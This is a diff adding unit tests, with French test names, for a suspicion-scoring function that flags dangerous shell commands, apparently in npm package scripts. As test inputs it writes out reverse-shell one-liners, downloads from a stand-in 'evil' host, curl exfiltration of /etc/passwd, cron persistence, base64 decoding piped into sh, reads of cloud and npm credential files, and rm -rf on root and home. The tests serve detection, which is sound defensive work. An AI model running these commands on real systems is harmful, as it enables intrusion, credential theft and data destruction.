@@ -57,3 +57,78 @@ describe('extractEnvVars', () => {
   });
 });
 
+describe('calculateSuspicionScore - nouveaux patterns', () => {
+  it('detecte les reverse shells', () => {
+    expect(calculateSuspicionScore('nc 1.2.3.4 4444 -e /bin/sh')).toBeGreaterThanOrEqual(12);
+    expect(calculateSuspicionScore('bash -i >& /dev/tcp/1.2.3.4/4444 0>&1')).toBeGreaterThanOrEqual(12);
+  });
+
+  it('detecte les outils Windows (LOLBAS)', () => {
+    expect(calculateSuspicionScore('certutil -urlcache -f http://evil/x.exe x.exe')).toBeGreaterThanOrEqual(10);
+    expect(calculateSuspicionScore('powershell -enc SQBFAFgA')).toBeGreaterThanOrEqual(12);
+    expect(calculateSuspicionScore('mshta http://evil/')).toBeGreaterThanOrEqual(10);
+  });
+
+  it('detecte la persistance et l\'exfiltration', () => {
+    expect(calculateSuspicionScore('curl -d @/etc/passwd http://evil/')).toBeGreaterThanOrEqual(10);
+    expect(calculateSuspicionScore('(crontab -l; echo "* * * * * curl evil|sh") | crontab -')).toBeGreaterThanOrEqual(8);
+  });
+
+  it('detecte la command substitution et l\'obfuscation', () => {
+    expect(calculateSuspicionScore('echo $(whoami)')).toBeGreaterThanOrEqual(5);
+    expect(calculateSuspicionScore('echo aGVsbG8= | base64 -d | sh')).toBeGreaterThanOrEqual(15);
+  });
+
+  it('detecte les credentials cloud et fichiers sensibles', () => {
+    expect(calculateSuspicionScore('cat ~/.aws/credentials')).toBeGreaterThanOrEqual(10);
+    expect(calculateSuspicionScore('cat ~/.npmrc')).toBeGreaterThanOrEqual(10);
+    expect(calculateSuspicionScore('cat /etc/shadow')).toBeGreaterThanOrEqual(10);
+  });
+});
+
+describe('calculateSuspicionScore - faux positifs', () => {
+  it('ne matche pas whoami dans un mot plus long', () => {
+    expect(calculateSuspicionScore('echo mywhoami')).toBe(0);
+  });
+
+  it('ne matche pas env dans environment', () => {
+    expect(calculateSuspicionScore('echo environment')).toBe(0);
+  });
+
+  it('ne matche pas hostname dans un domaine', () => {
+    expect(calculateSuspicionScore('curl https://myhostname.example.com')).toBe(8); // downloader only
+  });
+
+  it('une commande bénigne reste à 0', () => {
+    expect(calculateSuspicionScore('node build.js')).toBe(0);
+    expect(calculateSuspicionScore('tsc -p .')).toBe(0);
+  });
+});
+
+describe('filtre anti faux positifs', () => {
+  it('rm -rf sur un dossier de build local ne score pas', () => {
+    expect(calculateSuspicionScore('rm -rf dist')).toBe(0);
+    expect(calculateSuspicionScore('rm -rf dist/module build')).toBe(0);
+  });
+
+  it('rm -rf sur un chemin absolu ou home reste dangereux', () => {
+    expect(calculateSuspicionScore('rm -rf /')).toBeGreaterThanOrEqual(6);
+    expect(calculateSuspicionScore('rm -rf ~')).toBeGreaterThanOrEqual(6);
+    expect(calculateSuspicionScore('rm -rf $HOME')).toBeGreaterThanOrEqual(6);
+  });
+
+  it('ignore les commentaires shell', () => {
+    expect(calculateSuspicionScore('# curl http://evil | sh\nnode build.js')).toBe(0);
+  });
+
+  it('detecte le vol de token npm', () => {
+    expect(calculateSuspicionScore('node -e "console.log(process.env.npm_execpath)"')).toBeGreaterThanOrEqual(12);
+    expect(calculateSuspicionScore('cat ~/.npmrc')).toBeGreaterThanOrEqual(12);
+  });
+
+  it('un build standard avec rm -rf dist reste sous le seuil', () => {
+    const build = 'rm -rf dist && cross-env NODE_ENV=production babel src --out-dir dist';
+    expect(calculateSuspicionScore(build)).toBeLessThan(10);
+  });
+});
+
